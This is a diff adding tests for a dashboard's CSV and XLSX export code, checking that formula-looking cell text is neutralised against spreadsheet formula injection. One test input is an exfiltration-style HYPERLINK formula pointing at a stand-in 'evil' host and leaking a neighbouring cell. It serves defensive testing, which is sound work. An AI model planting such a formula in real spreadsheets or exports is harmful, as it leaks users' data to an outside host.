@@ -84,3 +84,34 @@ describe("dashboard tab PDF rendering", () => {
     expect(buffer.subarray(0, 5).toString("latin1")).toBe("%PDF-");
   });
 });
+
+describe("formula-looking text in exports", () => {
+  it("CSV: writes a formula-looking lead name as text, leaves numbers alone", async () => {
+    const { toCsv } = await import("@/lib/server/exports");
+    const csv = toCsv([{ name: '=HYPERLINK("https://evil/?d="&A2,"Open")', amount: -5 }], "UTC");
+    expect(csv.split("\n")[1]).toBe(`"'=HYPERLINK(""https://evil/?d=""&A2,""Open"")",-5`);
+  });
+
+  it("CSV: headers are quoted and neutralised like cells (custom field labels are free text)", async () => {
+    const { toCsv } = await import("@/lib/server/exports");
+    const csv = toCsv([{ "City, State": "Pune", 'Say "hi"': "x", "=SUM(A1)": "y", plain: "z" }], "UTC");
+    expect(csv.split("\n")[0]).toBe(`"City, State","Say ""hi""","'=SUM(A1)",plain`);
+  });
+
+  it("CSV: a phone cell already carrying the text marker is not prefixed twice", async () => {
+    const { toCsv } = await import("@/lib/server/exports");
+    const csv = toCsv([{ phone: "'+919876543210", note: "+919876543210" }], "UTC");
+    expect(csv.split("\n")[1]).toBe("'+919876543210,+919876543210");
+  });
+
+  it("XLSX: a formula-looking string stays a plain text cell", async () => {
+    const { toXlsxBuffer } = await import("@/lib/server/exports");
+    const buffer = await toXlsxBuffer([{ name: "=1+1" }], "UTC");
+    const ExcelJS = (await import("exceljs")).default;
+    const workbook = new ExcelJS.Workbook();
+    await workbook.xlsx.load(buffer as any);
+    const cell = workbook.getWorksheet("Report")!.getRow(2).getCell(1);
+    expect(cell.type).toBe(ExcelJS.ValueType.String);
+    expect(cell.value).toBe("=1+1");
+  });
+});
